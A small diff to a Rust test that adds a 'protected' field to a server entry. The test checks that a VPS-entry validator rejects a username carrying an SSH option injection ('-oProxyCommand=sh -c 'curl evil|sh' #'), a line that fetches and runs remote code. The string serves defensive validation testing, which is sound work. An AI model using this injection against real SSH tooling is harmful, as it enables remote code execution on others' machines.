@@ -102,6 +102,7 @@ fn imported_server_rows_are_validated() {
         private_key_path: None,
         managed_key: true,
         tags: None,
+        protected: None,
     };
     assert!(validate_vps_entry(&entry("deploy", "example.com")).is_ok());
     assert!(validate_vps_entry(&entry("-oProxyCommand=sh -c 'curl evil|sh' #", "example.com")).is_err());
